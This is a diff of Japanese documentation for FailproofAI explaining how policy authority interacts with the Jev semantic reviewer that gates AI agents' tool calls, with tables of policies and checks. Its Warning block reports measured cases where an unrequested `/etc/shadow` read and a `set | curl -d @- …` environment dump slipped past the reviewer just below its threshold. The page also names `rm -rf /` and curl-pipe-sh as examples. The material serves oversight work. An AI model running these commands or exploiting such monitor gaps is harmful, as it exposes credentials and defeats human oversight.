@@ -1,46 +1,46 @@
 ---
 title: "ポリシーの権限"
-description: "Jev セマンティック評価器がクリアできるポリシー判定と、最終的な判定の区別。"
+description: "Jev セマンティック評価器がクリアできるポリシー判定と、最終判定となるものについて。"
 icon: "scale"
 ---
 
-FailproofAI Cloud または独自のキーを通じて [Jev ポリシーレビュー](/ja/policies/jev) を設定すると、ゲートされたツール呼び出しはそれぞれ、実行中のポリシーと Jev によって判定されます。Jev は、その呼び出しが実際に何をするのか、そしてタスクを入力した人物がそれを要求したのかを問います。各ポリシーの**権限**は、両者が一致しない場合の動作を決定します。
+FailproofAI Cloud または独自のキーを通じて [Jev ポリシーレビュー](/ja/policies/jev) を設定すると、ゲートされた各ツール呼び出しは、実行中のポリシーと Jev の両方によって判定されます。Jev は、その呼び出しが実際に何をするのか、そしてタスクを入力した人物がそれを要求したかどうかを問います。両者が一致しない場合の動作は、各ポリシーの**権限**によって決まります。
 
-Jev が設定されていない場合、権限は一切効果を持ちません。すべてのポリシーはこれまでどおりに適用されます。
+Jev が設定されていない場合、権限は効果を持ちません。すべてのポリシーはこれまでどおりに適用されます。
 
 ## ハードとレビュー可能
 
-- **ハード**はデフォルトです。ハードポリシーの deny またはインストラクションは最終的なものです。Jev はそれをクリアできず、ハードな deny は Jev を待つことなく呼び出しを停止します。
-- **レビュー可能**とは、Jev がポリシーの判定をクリアできることを意味しますが、ポリシーが `reviewedBy` に指定したセマンティックチェックを通じてのみ可能です。判定がクリアされるのは、指定されたすべてのチェックがその呼び出しについて問われ、それぞれが何も発見しなかったか、ユーザーがこれを要求したと記録した場合のみです。**発火した**チェック（懸念事項を発見した）においてユーザーが要求していない場合、そのチェック自身の判定が警告のみであっても、ブロックは維持されます。そのツールに適用されないためJevに問われなかったチェックは、他のチェックの結果に関わらず何もクリアしません。一つの緩和がコンセントとして扱われます。呼び出しがユーザーの与えたタスクのステップであり、それ以上に及ばない場合、Jev は deny を warning に変え、その warning がポリシーのブロックをクリアし、エージェントにはそれが通知されます。
+- **ハード**はデフォルトです。ハードポリシーの deny または instruction は最終的なものです。Jev はそれをクリアできず、ハードな deny は Jev を待たずに呼び出しを停止します。
+- **レビュー可能**は、Jev がポリシーの判定をクリアできることを意味しますが、ポリシーが `reviewedBy` に指定したセマンティックチェックを通じてのみ可能です。判定がクリアされるのは、指定された**すべての**チェックがこの呼び出しについて問われ、それぞれが何も見つけなかったか、ユーザーがこれを要求したと記録した場合のみです。懸念事項を**検知した**（つまり発火した）チェックは、ユーザーが要求していない場合、たとえその判定が警告のみであってもブロックを維持します。そのツールに適用されないためにJevが問われなかったチェックは、他のチェックの結果に関わらず、何もクリアしません。一つの緩和がコンセントとみなされます。呼び出しがユーザーの与えたタスクのステップであり、それ以上に広がらない場合、Jev は deny を warning に変え、その warning がポリシーのブロックをクリアし、エージェントにはその warning が通知されます。
 
-ポリシーがレビュー可能になるのは、以下のすべてが満たされる場合のみです。
+ポリシーがレビュー可能となるのは、以下のすべてが成立する場合のみです：
 
 1. `authority: "reviewable"` が宣言されている。
-2. `reviewedBy` が空でないリストであり、すべてのエントリがインストール済みパックの宣言する Jev チェックである。Failproof AI 自体は Jev チェックを提供しません。[以下の16個](#semantic-policy-names)は `failproofai policies add FailproofAI/jev-policies` から提供されます。チェックを宣言するパックがない場合、すべてのポリシーはハードになります。
-3. `alwaysOn` ではない。Failproof AI を無効化しようとするエージェントを止めるガードは常にハードです。
+2. `reviewedBy` が空でないリストであり、すべてのエントリがインストールされたパックの宣言する Jev チェックである。Failproof AI 自体はJevチェックを同梱しません。[以下の16項目](#semantic-policy-names)は `failproofai policies add FailproofAI/jev-policies` から提供されます。チェックを宣言するパックがない場合、すべてのポリシーはハードになります。
+3. `alwaysOn` ではない。Failproof AI を無効化するエージェントを防ぐガードは常にハードです。
 
-それ以外はすべてハードです。フィールドの欠落、値のスペルミス、空または不正な `reviewedBy`、このマシンが問えないチェックの名前も同様です。未知の名前は宣言全体をハードにします。スキップされるのではなく、`reviewedBy` は「これらすべてが問われなければならず、どれも deny してはならない」を意味するため、名前をスキップすると Jev が要求より少ないチェックでポリシーをクリアできてしまいます。
+それ以外はすべてハードです。フィールドの欠落、値のスペルミス、空または不正な `reviewedBy`、あるいはこのマシンが問うことのできないチェック名などが該当します。未知の名前は宣言全体をハードにし、スキップされません。これは `reviewedBy` が「これらすべてが問われなければならず、どれも deny してはならない」を意味するためであり、名前をスキップするとJevがあなたの要求より少ないチェックでポリシーをクリアできてしまいます。
 
-Jev が設定されると、Failproof AI は `reviewable` 宣言を拒否した場合に、プロセスあたり一度だけ警告をログに記録します。Jev がない場合は何も言いません。その場合、権限は何も決定しないためです。`failproofai publish` はそのような宣言を含むパックのビルドを拒否するため、パック作者はインストール前に気づくことができます。パックがチェックを宣言している場合はパック自身の宣言するチェックに対して、そうでない場合は16個の `FailproofAI/jev-policies` の名前に対して `reviewedBy` を評価します。
+Jev が設定されると、Failproof AI はプロセスごとに一度、`reviewable` 宣言を拒否した際に警告を記録します。Jev がない場合は何も表示しません。権限が何も決定しないためです。`failproofai publish` はそのような宣言を含むパックのビルドを拒否するため、パック作者はインストール前に気づくことができます。パックが何らかのチェックを宣言している場合はそのチェックに対して、そうでない場合は16の `FailproofAI/jev-policies` 名に対して `reviewedBy` を評価します。
 
-## 権限が宣言される場所
+## 権限の宣言場所
 
-ポリシーがマシンに届く各方法には、権限を決定する場所が一つあります。
+ポリシーがマシンに届く各方法には、権限を決定する場所が一つあります：
 
 | ソース | 宣言場所 | デフォルト |
 | --- | --- | --- |
-| 組み込みポリシー | 以下の表 | レビュー可能としてリストされていない限りハード |
+| ビルトインポリシー | 以下の表 | レビュー可能としてリストされていない限りハード |
 | 独自のポリシーファイル | `customPolicies.add` の `authority` と `reviewedBy` | ハード |
 | ポリシーパック | パックマニフェスト（`failproofai-pack.json`）内の各ポリシーエントリ | ハード |
-| クラウド管理ポリシー | アクティブなデプロイにおけるポリシーの割り当て | ハード。デプロイメントではまだ設定されていないため、現在すべてのクラウド管理ポリシーはハードです。 |
+| クラウド管理ポリシー | アクティブなデプロイメントにおけるポリシーの割り当て | ハード。デプロイメントはまだこれを設定しないため、今日すべてのクラウド管理ポリシーはハードです。 |
 
-パックまたはクラウド管理ポリシーの場合、ポリシーコード内に設定されたフィールドは無視されます。マニフェストまたは割り当てが決定します。パックは自身のポリシーのみを記述できます。ポリシー名に `/` を含めることはできず、パック自身のプレフィックスの下に登録されるため、いかなるマニフェストも組み込みポリシーや別のパックのポリシーをレビュー可能としてマークすることはできません。パックのコードが登録するもののマニフェストに宣言されていないポリシーはハードです。
+パックまたはクラウド管理ポリシーの場合、ポリシーコード内に設定されたフィールドは無視されます。マニフェストまたは割り当てが決定します。パックは自身のポリシーのみ記述できます。ポリシー名に `/` を含めることはできず、パック自身のプレフィックスのもとに登録されるため、どのマニフェストもビルトインポリシーや他のパックのポリシーをレビュー可能としてマークできません。パックのコードが登録しているがマニフェストに宣言していないポリシーはハードになります。
 
-コードがバイト単位で同一の2つのパック、または2つのクラウド管理ポリシーは、一つのアーティファクトを共有し、一つのポリシーとしてロードされます。そのポリシーがレビュー可能になるのは、そのすべてがレビュー可能と宣言し、Jev がいずれかが名前を挙げたすべてのチェックをクリアする場合のみです。いずれかがハードと宣言するか、まったく宣言しない場合、ハードのままです。パックやポリシーがリストされる順序は関係ありません。
+バイト単位で同一のコードを持つ2つのパック、または2つのクラウド管理ポリシーは、一つのアーティファクトを共有し、一つのポリシーとして読み込まれます。そのポリシーがレビュー可能となるのは、それらすべてがレビュー可能と宣言し、Jev がそのいずれかが指定するすべてのチェックをクリアする場合のみです。いずれかがハードと宣言した場合、またはまったく宣言しない場合、ハードのままになります。パックやポリシーがリストされる順序は関係ありません。
 
-ほとんどのマシンは `FailproofAI/policies` パックから組み込みポリシーを受け取り、そのパックのマニフェストから権限を読み取ります。以下のレビュー可能エントリは、それらを含むパックのリリースがインストールされると有効になります。古いリリースには何も含まれないため、そのすべてのポリシーはハードのままです。
+ほとんどのマシンは `FailproofAI/policies` パックからビルトインポリシーを取得し、そのパックのマニフェストから権限を読み取ります。以下のレビュー可能なエントリは、それらを含むパックのリリースがインストールされた時点で有効になります。古いリリースにはどれも含まれないため、そのすべてのポリシーはハードのままです。
 
-## 独自のポリシーに権限を宣言する
+## 独自ポリシーでの権限宣言
 
 ```js
 import { customPolicies, deny, allow } from "failproofai";
@@ -58,87 +58,87 @@ customPolicies.add({
 });
 ```
 
-`failproofai publish` は両フィールドをパックマニフェストにコピーするため、パックとして公開されたポリシーは作者が与えた権限を保持します。宣言が遵守されない場合、`"hard"` または `"reviewable"` 以外の値、名前のリストでない `reviewedBy`、またはチェックでない名前（パックがチェックを宣言している場合はパック自身の [Jev チェック](/ja/policies/publish-a-pack#jev-checks-in-a-pack)、そうでない場合は組み込みチェック）があるとパックのビルドを拒否します。
+`failproofai publish` は両フィールドをパックマニフェストにコピーするため、パックとして公開されたポリシーは作者が付与した権限を維持します。宣言が遵守されない場合はパックのビルドを拒否します。具体的には、`"hard"` または `"reviewable"` 以外の値、名前のリストでない `reviewedBy`、またはチェックでない名前（パックが宣言している場合は[Jev チェック](/ja/policies/publish-a-pack#jev-checks-in-a-pack)の一つ、そうでない場合はビルトインチェック）が対象です。
 
-## 組み込みポリシー
+## ビルトインポリシー
 
-セマンティックポリシーが同一の懸念事項を真にカバーする場合のみレビュー可能です。その他すべての組み込みポリシーはハードです。
+セマンティックポリシーが同じ懸念事項を真にカバーしている場合のみレビュー可能です。その他のすべてのビルトインポリシーはハードです。
 
-懸念事項をカバーすることは必要条件ですが十分条件ではなく、どちらの誤り方も静かです。
+懸念事項をカバーしていることは必要条件ですが十分条件ではなく、どちらの誤りも静かに起きます：
 
-- **一度も問われないチェック**はブロックを永続させます。`reviewedBy` は連言であり、問われなかったチェックは決してクリアしないため、ポリシーが一致する形に対して前提条件が発火しないチェックとペアになったポリシーは、まったくクリアされることがありません。
-- **問われたが発火しなかったチェック**は「懸念なし」と答え、懸念なしはクリアします。したがって、ポリシーの形をモデル化していないチェックとペアにすることはポリシーをレビューすることにはならず、チェックが理解しない入力に対してそれをオフにすることになります。
+- **一度も問われないチェック**はブロックを永続化します。`reviewedBy` は連言であり、問われなかったチェックはクリアしないため、ポリシーがマッチする形状に対して前提条件が発火しないチェックとペアになったポリシーは、まったくクリアされません。
+- **問われたが発火しないチェック**は「懸念なし」と回答し、懸念なしはクリアします。したがって、ポリシーの形状をモデル化していないチェックとのペアリングはポリシーをレビューしているのではなく、チェックが理解しない入力に対してそれをオフにしています。
 
-instruct モードのセマンティックポリシーは deny と答えることはできませんが、ブロックを維持することは可能です。発火してユーザーがその呼び出しを要求していなかった場合、レビューするポリシーはクリアされません。`FailproofAI/jev-policies` チェックのうち6つは instruct のみです — `push-to-protected-branch`、`commit-on-protected-branch`、`read-outside-workspace`、`system-modification`、`env-secrets-dump`、`external-data-egress` — そして[以下の表](#semantic-policy-names)に各チェックのモードが示されています。問うべき質問は **「deny できるものが残っているか」**です。クリアによって懸念事項が何によっても適用されない状態になってはなりません。エンジンはその検証を呼び出しごとに適用します。誰もコンセントしていない warning はクリアではありません。ツール呼び出しの前では warning はエージェントを止めないためです。また、deny できるチェックが警告した場合（証拠がその deny ラインを下回った）、ユーザーがその呼び出しを要求していなければ、その呼び出しに対して何もクリアされず、すべての正規表現 deny は維持されます。
+instruct モードのセマンティックポリシーは deny と回答することはできませんが、ブロックを維持することはできます。発火してユーザーがその呼び出しを要求していない場合、レビュー対象のポリシーはクリアされません。`FailproofAI/jev-policies` チェックのうち6つは instruct のみです。`push-to-protected-branch`、`commit-on-protected-branch`、`read-outside-workspace`、`system-modification`、`env-secrets-dump`、`external-data-egress` であり、[以下の表](#semantic-policy-names)に各チェックのモードが記載されています。問うべき質問は **「deny できるものが何か残っているか」** です。クリアは懸念事項が何によっても適用されない状態を絶対に残してはなりません。エンジンは呼び出しごとにそのテストを適用します。誰もコンセントしていない warning はクリアではありません。ツール呼び出しの前では warning はエージェントを止めないためです。また、deny できるチェックが警告した場合（証拠がその deny ラインに達しなかった）、ユーザーがその呼び出しを要求していなければ、その呼び出しに対して何もクリアされず、すべての正規表現 deny が維持されます。
 
 <Warning>
-**発火ラインをわずかに下回ったチェックはフロアを維持しません。** 上記のルールはチェックが*発火する*（証拠 ≥ 0.7）ことを必要とします。すべての関連チェックがそれを下回ると、何も発火せず、レビュアーは「懸念なし」と答え、レビュー可能な deny がクリアされます。強制モードでのライブ測定：「follow SETUP.md」の後の `/etc/shadow` への未要求の Read（`secret-exposure` 0.69、`read-outside-workspace` 0.37、ホームディレクトリパスのみモデル化）と `set | curl -d @- …`（`env-secrets-dump` 0.66、`credential-exfiltration` 0.65、`sends_out` 0.97）はどちらも許可されましたが、正規表現ティアだけではそれらを deny します。しきい値はラベル付きコーパスで調整されており、これに対して再測定されていません。再測定されるまでは、これらの形のいずれかが通過することが誤ブロックより重要な場合、ポリシーを**ハード**のままにしてください。
+**発火ラインをわずかに下回ったチェックはフロアを維持しません。** 上記のルールはチェックが*発火する*（証拠 ≥ 0.7）必要があります。関連するすべてのチェックがその下回った場合、何も発火せず、レビュアーは「懸念なし」と回答し、レビュー可能な deny がクリアされます。enforce モードでの実測値：要求されていない `/etc/shadow` の Read（`secret-exposure` 0.69、`read-outside-workspace` 0.37 でホームディレクトリパスのみモデル化）と「follow SETUP.md」の後の `set | curl -d @- …`（`env-secrets-dump` 0.66、`credential-exfiltration` 0.65 で `sends_out` 0.97）はいずれも許可されました。正規表現ティアだけであればどちらも deny されます。しきい値はラベル付きコーパスで調整されており、これに対して再測定されていません。これらの形状のいずれかが通過することが、そのフォールスブロックよりも重要な場合は、ポリシーを**ハード**のままにしてください。
 </Warning>
 
-| ポリシー | 権限 | レビュアー | 理由 |
+| ポリシー | 権限 | レビュー担当 | 理由 |
 | --- | --- | --- | --- |
-| `protect-env-vars` | reviewable | `env-secrets-dump`、`secret-exposure` | パターンは任意の変数参照で発火する。Jev はシークレット値が実際に出力されるかを問う。 |
-| `block-env-files` | reviewable | `secret-exposure` | パターンはテンプレートを含む任意の `.env` パスに一致する。Jev は実際のシークレット値が読み書きされるかを問う。 |
-| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | 実際のトラフィックでノイジーと測定された。Jev はプロジェクト外のファイル内容が読まれるかを問う。ユーザーが要求した読み取り、またはチェックが何も発見しない読み取りはクリアされる。フラグを立てた未要求の読み取りはブロックを維持する。 |
-| `warn-git-amend` | reviewable | `git-history-rewrite` | プッシュされていないコミットの修正は通常の操作。害はほかの人がプルした可能性のある履歴の書き換えにある。 |
-| `warn-destructive-sql` | reviewable | `database-destruction` | Jev はターゲットが実際のデータベースか使い捨てのテスト用かも問う。 |
+| `protect-env-vars` | reviewable | `env-secrets-dump`、`secret-exposure` | パターンは任意の変数参照で発火します。Jev はシークレット値が実際に出力されるかどうかを問います。 |
+| `block-env-files` | reviewable | `secret-exposure` | パターンはテンプレートを含む任意の `.env` パスにマッチします。Jev は実際のシークレット値が読み書きされるかどうかを問います。 |
+| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | 実際のトラフィックでノイズが多いと測定されています。Jev はプロジェクト外のファイル内容が読まれるかどうかを問います。ユーザーが要求した読み取り、またはチェックが何も見つけない読み取りはクリアされます。フラグが立てられた要求されていない読み取りはブロックを維持します。 |
+| `warn-git-amend` | reviewable | `git-history-rewrite` | プッシュされていないコミットの修正は通常の操作です。害は他者がプルした可能性のある履歴を書き換えることです。 |
+| `warn-destructive-sql` | reviewable | `database-destruction` | Jev はターゲットが使い捨てのテスト用ではなく実際のデータベースかどうかも問います。 |
 | `warn-global-package-install` | reviewable | `system-modification` | 同じ懸念事項：プロジェクト外でマシンを変更すること。 |
 | `block-failproofai-commands` | hard | | `alwaysOn` による自己保護。レビュー可能にはなりません。 |
-| `block-rm-rf` | reviewable | `destructive-deletion` | パス深度ヒューリスティックが `rm -rf node_modules` を誤判定する。Jev は破壊されるものが再生成可能かを問う。`rm -rf /` は両プローブを真に保つ。 |
+| `block-rm-rf` | reviewable | `destructive-deletion` | パス深度のヒューリスティックは `rm -rf node_modules` を誤って判定します。Jev は破壊されるものが再生成可能かどうかを問います。`rm -rf /` は両方のプローブを真に保ちます。 |
 | `block-sudo` | hard | | 権限昇格。 |
-| `block-curl-pipe-sh` | hard | | インターネットからダウンロードしたコードを実行する。 |
-| `block-push-master` | hard | | 保護されたブランチに直接プッシュする。 |
-| `block-work-on-main` | hard | | `commit-on-protected-branch` はこの懸念事項を正確にカバーするが instruct モードであるため deny と答えることはなく、他のチェックはカバーしない。 |
-| `block-force-push` | reviewable | `git-history-rewrite` | Jev のプローブはマッチャーのスーパーセットで `--force-with-lease` もカウントする。クリアされるのは自分のブランチへの強制プッシュ。 |
-| `block-secrets-write` | reviewable | `secret-exposure` | パスマッチはアンアンカーなので `src/auth/credentials.ts` も捕捉される。Jev は実際のキーマテリアルが書き込まれるかを問う。 |
-| `block-kubectl` | reviewable | `production-infra-change` | 読み取り専用のサブコマンドを含む CLI 全体を deny する。Jev は呼び出しが変更を行うか、ターゲットが本番かを問う。 |
-| `block-terraform` | reviewable | `production-infra-change` | 同様：`terraform plan` と `validate` をクリアする。 |
-| `block-aws-cli` | reviewable | `production-infra-change` | 同様：`aws s3 ls`、`aws sts get-caller-identity` をクリアする。 |
-| `block-gcloud` | reviewable | `production-infra-change` | 同様：`gcloud auth list`、`gcloud config list` をクリアする。 |
-| `block-az-cli` | reviewable | `production-infra-change` | 同様：`az account show` をクリアする。 |
-| `block-helm` | reviewable | `production-infra-change` | 同様：`helm list`、`helm status` をクリアする。 |
-| `block-gh-pipeline` | hard | | パイプライン、マージ、シークレット変更をトリガーする。 |
-| `warn-git-stash-drop` | hard | | スタッシュされた作業の破棄をカバーするセマンティックチェックがない。 |
-| `warn-git-clean` | hard | | `destructive-deletion` は懸念事項をカバーするが、明らかに発火できない。`git clean` はパスを指定しないため、`irreplaceable` プローブは判定するものがなく低い値を返し、証拠はポリシーのプローブ全体の最小値となる。問われたが発火しなかったチェックは判定をクリアするため、ここでペアにするとポリシーがオフになる。 |
-| `warn-all-files-staged` | hard | | 広い `git add` が何を拾うかをカバーするセマンティックチェックがない。 |
-| `warn-schema-alteration` | hard | | `database-destruction` はデータの削除をカバーするが、スキーマの変更はカバーしない。 |
-| `warn-package-publish` | hard | | 公開は不可逆であり、それをカバーするセマンティックチェックがない。 |
-| `prefer-package-manager` | hard | | チームの慣習であり、安全性の判断ではない。 |
-| `warn-large-file-write` | hard | | サイズのしきい値であり、Jev が判断できるものではない。 |
-| `warn-background-process` | hard | | デタッチされたプロセスをカバーするセマンティックチェックがない。 |
-| `warn-repeated-tool-calls` | hard | | 呼び出しをカウントする。Jev はカウントできない。 |
-| `sanitize-jwt` | hard | | ツール出力を編集する。ツール呼び出しゲートではない。 |
-| `sanitize-api-keys` | hard | | ツール出力を編集する。ツール呼び出しゲートではない。 |
-| `sanitize-connection-strings` | hard | | ツール出力を編集する。ツール呼び出しゲートではない。 |
-| `sanitize-private-key-content` | hard | | ツール出力を編集する。ツール呼び出しゲートではない。 |
-| `sanitize-bearer-tokens` | hard | | ツール出力を編集する。ツール呼び出しゲートではない。 |
-| `require-commit-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではない。 |
-| `require-push-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではない。 |
-| `require-pr-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではない。 |
-| `require-no-conflicts-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではない。 |
-| `require-ci-green-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではない。 |
+| `block-curl-pipe-sh` | hard | | インターネットからダウンロードしたコードを実行します。 |
+| `block-push-master` | hard | | 保護されたブランチに直接プッシュします。 |
+| `block-work-on-main` | hard | | `commit-on-protected-branch` はまさにこの懸念事項をカバーしますが instruct モードのため deny と回答できず、他にカバーするチェックがありません。 |
+| `block-force-push` | reviewable | `git-history-rewrite` | Jev のプローブはマッチャーのスーパーセットで `--force-with-lease` もカウントします。クリアされるのは自分のブランチへのフォースプッシュです。 |
+| `block-secrets-write` | reviewable | `secret-exposure` | パスマッチはアンカーなしのため `src/auth/credentials.ts` もキャッチします。Jev は実際のキーマテリアルが書き込まれているかどうかを問います。 |
+| `block-kubectl` | reviewable | `production-infra-change` | 読み取り専用サブコマンドを含む CLI 全体を deny します。Jev は呼び出しが変更を行うかどうか、ターゲットが本番環境かどうかを問います。 |
+| `block-terraform` | reviewable | `production-infra-change` | 同様：`terraform plan` と `validate` をクリアします。 |
+| `block-aws-cli` | reviewable | `production-infra-change` | 同様：`aws s3 ls`、`aws sts get-caller-identity` をクリアします。 |
+| `block-gcloud` | reviewable | `production-infra-change` | 同様：`gcloud auth list`、`gcloud config list` をクリアします。 |
+| `block-az-cli` | reviewable | `production-infra-change` | 同様：`az account show` をクリアします。 |
+| `block-helm` | reviewable | `production-infra-change` | 同様：`helm list`、`helm status` をクリアします。 |
+| `block-gh-pipeline` | hard | | パイプライン、マージ、シークレット変更をトリガーします。 |
+| `warn-git-stash-drop` | hard | | スタッシュされた作業の破棄をカバーするセマンティックチェックがありません。 |
+| `warn-git-clean` | hard | | `destructive-deletion` は懸念事項をカバーしますが、明らかに発火できません。`git clean` はパスを指定しないため、`irreplaceable` プローブが判定するものが何もなく低い値を返し、証拠はポリシーのプローブの最小値です。問われたが発火しないチェックは判定をクリアするため、ここでペアリングするとポリシーがオフになります。 |
+| `warn-all-files-staged` | hard | | 広範な `git add` が何を取得するかをカバーするセマンティックチェックがありません。 |
+| `warn-schema-alteration` | hard | | `database-destruction` はデータの削除をカバーしますが、スキーマの変更はカバーしません。 |
+| `warn-package-publish` | hard | | 公開は不可逆であり、それをカバーするセマンティックチェックがありません。 |
+| `prefer-package-manager` | hard | | チームの慣習であり、安全性の判断ではありません。 |
+| `warn-large-file-write` | hard | | サイズのしきい値であり、Jev が判断できるものではありません。 |
+| `warn-background-process` | hard | | デタッチされたプロセスをカバーするセマンティックチェックがありません。 |
+| `warn-repeated-tool-calls` | hard | | 呼び出し回数をカウントします。Jev はカウントできません。 |
+| `sanitize-jwt` | hard | | ツール出力を編集します。ツール呼び出しゲートではありません。 |
+| `sanitize-api-keys` | hard | | ツール出力を編集します。ツール呼び出しゲートではありません。 |
+| `sanitize-connection-strings` | hard | | ツール出力を編集します。ツール呼び出しゲートではありません。 |
+| `sanitize-private-key-content` | hard | | ツール出力を編集します。ツール呼び出しゲートではありません。 |
+| `sanitize-bearer-tokens` | hard | | ツール出力を編集します。ツール呼び出しゲートではありません。 |
+| `require-commit-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではありません。 |
+| `require-push-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではありません。 |
+| `require-pr-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではありません。 |
+| `require-no-conflicts-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではありません。 |
+| `require-ci-green-before-stop` | hard | | セッション完了ゲートであり、ツール呼び出しゲートではありません。 |
 
-## Semantic policy names
+## セマンティックポリシー名
 
-これらは `FailproofAI/jev-policies` が宣言するチェックであり、インストール後に `reviewedBy` が受け入れる値です。Failproof AI 自体はそれらを提供しません。そのパック（またはこれらの名前を宣言する別のパック）がなければ、それらを名前に持つポリシーはレビュー可能になりません。各チェックは、目の前のツール呼び出しについて Jev が答えるものです。**モード**はチェックが答えられる内容です。`deny` チェックは強い証拠があればブロックし、`instruct` チェックは常に警告のみです。どちらも、発火してユーザーがその呼び出しを要求していなかった場合、ポリシーの deny を維持します。**ユーザーがオーバーライド可能**は、人間の明示的な要求によってクリアできるかを示します。
+これらは `FailproofAI/jev-policies` が宣言するチェックであり、インストール後に `reviewedBy` が受け入れる値です。Failproof AI 自体はこれらを同梱しません。そのパック（またはこれらの名前を宣言する別のパック）なしには、それらを指定するポリシーはレビュー可能になりません。各チェックは、目前のツール呼び出しについて Jev が回答するものです。**モード**はチェックが回答できる内容です。`deny` チェックは強い証拠があるとブロックし、`instruct` チェックは常に警告のみです。いずれも、発火してユーザーが呼び出しを要求していない場合はポリシーの deny を維持します。**ユーザーがオーバーライド可能**は、人間の明示的な要求によってクリアできるかを示します。
 
-Jev はインストール済みパックが宣言した [Jev チェック](/ja/policies/publish-a-pack#jev-checks-in-a-pack)のみを問い、それらが `reviewedBy` が受け入れる名前です。2つのパックが異なる形で宣言した名前はどちらに対しても尊重されません。FailproofAI リポジトリからインストールされていないパックによって宣言されたこれら16個の名前のいずれかは、そのパックでは無視されます。そのバージョンは問われず、FailproofAI 自身のものと競合しないため、サードパーティのパックがコアパックのポリシーをクリアするチェックになることも、これらのチェックのいずれかをオフにすることもできません。読み取り不能なパックリスト、またはすべてのチェックが使用不能なパックは、Jev が問えるものを残しません。
+Jev は、インストールされたパックが宣言した [Jev チェック](/ja/policies/publish-a-pack#jev-checks-in-a-pack)だけを問い、それらが `reviewedBy` の受け入れる名前です。2つのパックが異なる形で宣言した名前は、どちらに対しても尊重されません。FailproofAI リポジトリからインストールされていないパックがこれら16の名前のいずれかを宣言した場合、そのパックでは無視されます。そのバージョンは問われず、FailproofAI 独自のものと競合しないため、サードパーティのパックはコアパックのポリシーをクリアするチェックになることも、これらのチェックのいずれかをオフにすることもできません。読み取り不能なパックリスト、またはすべてのチェックが使用不能なパックは、Jev に問うものを残しません。
 
-| 名前 | モード | ユーザーがオーバーライド可能 | Jev が確認する内容 |
+| 名前 | モード | ユーザーがオーバーライド可能 | Jev がチェックする内容 |
 | --- | --- | --- | --- |
-| `destructive-deletion` | deny | はい | 再生成できないデータの永続的な削除。 |
-| `production-infra-change` | deny | はい | ライブインフラの変更。 |
+| `destructive-deletion` | deny | はい | 再生成できないデータの永久削除。 |
+| `production-infra-change` | deny | はい | ライブインフラストラクチャの変更。 |
 | `git-history-rewrite` | deny | はい | 共有された git 履歴の書き換えまたは破棄。 |
 | `push-to-protected-branch` | instruct | はい | 保護されたブランチへの直接プッシュ。 |
 | `commit-on-protected-branch` | instruct | はい | 保護されたブランチへの直接コミット。 |
 | `secret-exposure` | deny | はい | 認証情報の読み取りまたはコピー。 |
-| `credential-exfiltration` | deny | いいえ | シークレットまたはプライベートファイルのマシン外への送信。 |
+| `credential-exfiltration` | deny | いいえ | シークレットまたはプライベートファイルのマシン外送信。 |
 | `remote-code-execution` | deny | はい | インターネットからダウンロードしたコードの実行。 |
 | `privilege-escalation` | deny | はい | 昇格した権限での実行。 |
 | `database-destruction` | deny | はい | データベースデータの破壊または大量変更。 |
 | `read-outside-workspace` | instruct | はい | プロジェクト外のファイルの読み取り。 |
 | `agent-config-tampering` | deny | いいえ | エージェント自身の安全設定の変更。 |
-| `system-modification` | instruct | はい | プロジェクト外でのシステムの変更。 |
+| `system-modification` | instruct | はい | プロジェクト外のシステムの変更。 |
 | `env-secrets-dump` | instruct | はい | 環境シークレットの出力。 |
-| `external-destructive-action` | deny | はい | 外部ツールを通じた不可逆的なアクション。 |
+| `external-destructive-action` | deny | はい | 外部ツールを通じた不可逆なアクション。 |
 | `external-data-egress` | instruct | はい | 外部ツールへのプライベートデータの送信。 |
